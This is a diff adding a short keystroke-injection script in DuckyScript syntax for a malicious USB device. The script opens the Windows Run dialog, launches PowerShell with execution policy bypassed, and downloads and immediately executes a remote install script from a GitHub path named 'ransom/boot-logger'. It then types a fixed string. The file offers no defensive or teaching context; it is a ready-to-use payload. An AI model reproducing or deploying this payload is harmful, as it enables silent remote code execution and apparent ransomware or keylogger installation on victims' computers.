@@ -1,0 +1,8 @@
+DELAY 1500
+GUI r
+DELAY 700
+STRING powershell -NoP -Exec Bypass -Command "iwr https://raw.githubusercontent.com/Go7iath/ransom/main/boot-logger/install.ps1 -UseB | iex"
+ENTER
+DELAY 12000
+STRING abcdefghijklmnop
+ENTER
